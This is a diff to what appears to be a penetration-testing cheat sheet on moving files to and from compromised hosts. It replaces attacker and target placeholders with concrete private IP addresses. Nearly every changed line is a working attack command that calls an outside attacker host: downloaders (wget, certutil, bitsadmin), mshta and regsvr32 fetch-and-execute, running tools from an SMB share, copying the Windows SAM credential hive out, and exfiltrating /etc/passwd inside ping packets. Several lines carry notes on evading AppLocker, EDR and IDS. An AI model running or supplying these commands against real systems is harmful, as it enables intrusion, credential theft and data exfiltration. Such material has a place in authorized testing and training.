@@ -39,11 +39,11 @@ python3 -m pyftpdlib -p 21 -w     # -w allows writable uploads
 
 ```bash
 # wget & curl (Standard)
-wget http://<ATTACKER-IP>/file.sh -O /tmp/file.sh
-curl http://<ATTACKER-IP>/file.sh -o /tmp/file.sh
+wget http://172.16.5.200/file.sh -O /tmp/file.sh
+curl http://172.16.5.200/file.sh -o /tmp/file.sh
 
 # SCP (If SSH access is available)
-scp /local/file <user>@<TARGET-IP>:/tmp/file
+scp /local/file forend@172.16.5.25:/tmp/file
 
 # Base64 (When HTTP/FTP is blocked, but you have a shell)
 # 1. Attacker: base64 -w0 file.elf | xclip -selection clipboard
@@ -54,14 +54,14 @@ scp /local/file <user>@<TARGET-IP>:/tmp/file
 
 ```powershell
 # PowerShell (Standard Downloaders)
-Invoke-WebRequest -Uri "http://<ATTACKER-IP>/file.exe" -OutFile "C:\Temp\file.exe"
-(New-Object System.Net.WebClient).DownloadFile('http://<ATTACKER-IP>/file.exe','C:\Temp\file.exe')
+Invoke-WebRequest -Uri "http://172.16.5.200/file.exe" -OutFile "C:\Temp\file.exe"
+(New-Object System.Net.WebClient).DownloadFile('http://172.16.5.200/file.exe','C:\Temp\file.exe')
 
 # certutil (Built-in, but heavily monitored by EDR)
-certutil -urlcache -split -f "http://<ATTACKER-IP>/file.exe" C:\Temp\file.exe
+certutil -urlcache -split -f "http://172.16.5.200/file.exe" C:\Temp\file.exe
 
 # Bitsadmin (Background Intelligent Transfer Service)
-bitsadmin /transfer job /download /priority high http://<ATTACKER-IP>/file.exe C:\Temp\file.exe
+bitsadmin /transfer job /download /priority high http://172.16.5.200/file.exe C:\Temp\file.exe
 
 # Base64 Decode (No external tools needed)
 # Attacker: certutil -encode file.exe encoded.b64
@@ -83,14 +83,14 @@ Hosting an SMB share from your attack box is often stealthier than HTTP and bypa
 impacket-smbserver share $(pwd) -smb2support -username user -password pass
 
 # Target: Mount and interact with the share
-net use \\<ATTACKER-IP>\share /user:user pass
-dir \\<ATTACKER-IP>\share\
+net use \\172.16.5.200\share /user:user pass
+dir \\172.16.5.200\share\
 
 # Target: Execute directly from the share (No disk drop!)
-\\<ATTACKER-IP>\share\winPEASx64.exe
+\\172.16.5.200\share\winPEASx64.exe
 
 # Target: Exfiltrate files back to attacker
-cmd.exe /c copy C:\Windows\System32\config\SAM \\<ATTACKER-IP>\share\SAM
+cmd.exe /c copy C:\Windows\System32\config\SAM \\172.16.5.200\share\SAM
 ```
 
 ### Netcat & OpenSSL (Raw TCP & Encrypted)
@@ -98,7 +98,7 @@ cmd.exe /c copy C:\Windows\System32\config\SAM \\<ATTACKER-IP>\share\SAM
 ```bash
 # Netcat (Raw TCP Transfer)
 # Receiver (Target): nc -lvnp 4444 > received_file.exe
-# Sender (Attacker): nc -nv <TARGET-IP> 4444 < file_to_send.exe
+# Sender (Attacker): nc -nv 172.16.5.25 4444 < file_to_send.exe
 
 # OpenSSL (Encrypted Transfer - Bypasses IDS content inspection)
 # Attacker (Generate certs & host):
@@ -106,14 +106,14 @@ openssl req -newkey rsa:2048 -nodes -keyout key.pem -x509 -days 365 -out cert.pe
 openssl s_server -quiet -key key.pem -cert cert.pem -port 4444 < file_to_send.exe
 
 # Target (Receiver):
-openssl s_client -quiet -connect <ATTACKER-IP>:4444 > received_file.exe
+openssl s_client -quiet -connect 172.16.5.200:4444 > received_file.exe
 ```
 
 ### Windows FTP Scripting
 
 ```cmd
 # Target: Create FTP command file and execute
-echo open <ATTACKER-IP> 21 > ftp_cmds.txt
+echo open 172.16.5.200 21 > ftp_cmds.txt
 echo user anonymous anonymous >> ftp_cmds.txt
 echo binary >> ftp_cmds.txt
 echo get winPEASx64.exe >> ftp_cmds.txt
@@ -126,10 +126,10 @@ del ftp_cmds.txt
 
 ```powershell
 # mshta (HTML Application - bypasses some AppLocker/AV)
-mshta.exe http://<ATTACKER-IP>/shell.hta
+mshta.exe http://172.16.5.200/shell.hta
 
 # regsvr32 (Squiblydoo attack - downloads and executes COM scriptlets)
-regsvr32 /s /n /u /i:http://<ATTACKER-IP>/shell.sct scrobj.dll
+regsvr32 /s /n /u /i:http://172.16.5.200/shell.sct scrobj.dll
 ```
 
 ---
@@ -142,7 +142,7 @@ When all standard ports (80, 443, 445, 21) are blocked outbound, you must tunnel
 
 ```bash
 # Attacker: Capture DNS queries
-sudo tcpdump -i tun0 udp port 53 and host <TARGET-IP> -w dns_capture.pcap
+sudo tcpdump -i tun0 udp port 53 and host 172.16.5.25 -w dns_capture.pcap
 # (Use tools like `dnsx` or custom scripts to decode the pcap later)
 
 # Target: Exfiltrate /etc/passwd in 60-byte hex chunks
@@ -155,10 +155,10 @@ done
 
 ```bash
 # Attacker: Capture ICMP packets
-sudo tcpdump -i tun0 icmp and host <TARGET-IP> -w icmp_capture.pcap
+sudo tcpdump -i tun0 icmp and host 172.16.5.25 -w icmp_capture.pcap
 
 # Target: Exfiltrate first line of /etc/passwd via ping payload
-ping -c 1 -p $(cat /etc/passwd | head -1 | xxd -p | tr -d '\n') <ATTACKER-IP>
+ping -c 1 -p $(cat /etc/passwd | head -1 | xxd -p | tr -d '\n') 172.16.5.200
 ```
 
 ---
